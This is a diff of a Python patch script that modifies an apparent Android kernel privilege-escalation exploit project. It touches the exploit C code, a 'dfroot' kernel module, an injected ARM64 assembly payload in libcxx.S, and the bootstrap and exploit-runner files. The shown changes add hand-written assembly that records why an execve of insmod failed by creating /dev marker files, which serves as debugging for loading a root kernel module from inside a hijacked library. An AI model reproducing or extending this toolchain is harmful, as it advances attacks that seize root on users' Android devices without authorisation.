@@ -142,16 +142,14 @@ def patch_exp_c(path: pathlib.Path) -> None:
         "android12-5.10 table row",
     )
 
-    if "/dev/dfmod_ok" not in text:
+    if "/dev/dfexec_eacces" not in text:
         lines = text.splitlines(keepends=True)
         out = []
         inserted = False
         extra = [
-            '        { "/dev/dfmod_ok", "finit_module ok / dfroot init ran", -1 },\n',
-            '        { "/dev/dfmod_selinux", "finit_module failed: EPERM/EACCES", -1 },\n',
-            '        { "/dev/dfmod_invalid", "finit_module failed: EINVAL/ENOEXEC", -1 },\n',
-            '        { "/dev/dfmod_other", "finit_module failed: other errno", -1 },\n',
-            '        { "/dev/dfmod_openfail", "finit_module open failed", -1 },\n',
+            '        { "/dev/dfexec_eacces", "execve insmod failed: EACCES", -1 },\n',
+            '        { "/dev/dfexec_enoent", "execve insmod failed: ENOENT", -1 },\n',
+            '        { "/dev/dfexec_other", "execve insmod failed: other errno", -1 },\n',
         ]
         for ln in lines:
             out.append(ln)
@@ -372,6 +370,68 @@ def patch_libcxx_asm(path: pathlib.Path) -> None:
     path.write_text(text)
 
 
+def patch_libcxx_execmark(path: pathlib.Path) -> None:
+    text = path.read_text()
+    if "dfexec_eacces" in text:
+        print(f"{path}: already patched")
+        return
+
+    marker_pos = text.find("\nmyexit:\n")
+    if marker_pos < 0:
+        marker_pos = text.find("\nmyexit:")
+    if marker_pos < 0:
+        raise SystemExit(f"{path}: myexit label not found")
+
+    code = (
+        "\n"
+        "    // execve failed; w0 = -errno\n"
+        "    adr     x1, dfexec_other_str\n"
+        "    cmn     w0, #2\n"
+        "    b.eq    dfexec_enoent_mk\n"
+        "    cmn     w0, #13\n"
+        "    b.eq    dfexec_eacces_mk\n"
+        "    b       dfexec_mk\n"
+        "dfexec_enoent_mk:\n"
+        "    adr     x1, dfexec_enoent_str\n"
+        "    b       dfexec_mk\n"
+        "dfexec_eacces_mk:\n"
+        "    adr     x1, dfexec_eacces_str\n"
+        "dfexec_mk:\n"
+        "    mov     x0, -100\n"
+        "    movl    x2, (O_CREAT|O_EXCL|O_CLOEXEC)\n"
+        "    mov     x3, xzr\n"
+        "    mov     x8, #SYS_openat\n"
+        "    svc     0\n"
+    )
+    text = text[:marker_pos] + code + text[marker_pos:]
+
+    data_anchor = (
+        "libcxx_ko_target_off:\n"
+        "    .int ko_target - libcxx_data\n"
+        "\n"
+        "    .align 4\n"
+        "\n"
+        "libcxx_start:\n"
+    )
+    data_new = (
+        "libcxx_ko_target_off:\n"
+        "    .int ko_target - libcxx_data\n"
+        "\n"
+        "dfexec_eacces_str:\n"
+        "    .asciz \"/dev/dfexec_eacces\"\n"
+        "dfexec_enoent_str:\n"
+        "    .asciz \"/dev/dfexec_enoent\"\n"
+        "dfexec_other_str:\n"
+        "    .asciz \"/dev/dfexec_other\"\n"
+        "\n"
+        "    .align 4\n"
+        "\n"
+        "libcxx_start:\n"
+    )
+    text = replace_once(path, text, data_anchor, data_new, "execfail markers")
+    path.write_text(text)
+
+
 def patch_bootstrap(path: pathlib.Path) -> None:
     text = path.read_text()
     if "--kmi" in text:
@@ -423,7 +483,7 @@ def main() -> None:
 
     patch_dfroot_c(root / "lkm" / "dfroot.c")
     patch_exp_c(root / "app" / "src" / "main" / "jni" / "exp.c")
-    patch_libcxx_asm(root / "app" / "src" / "main" / "jni" / "libcxx.S")
+    patch_libcxx_execmark(root / "app" / "src" / "main" / "jni" / "libcxx.S")
     patch_cmake(root / "app" / "src" / "main" / "jni" / "CMakeLists.txt")
     patch_bootstrap(root / "app" / "src" / "main" / "jni" / "bootstrap.c")
     patch_exploit_runner(
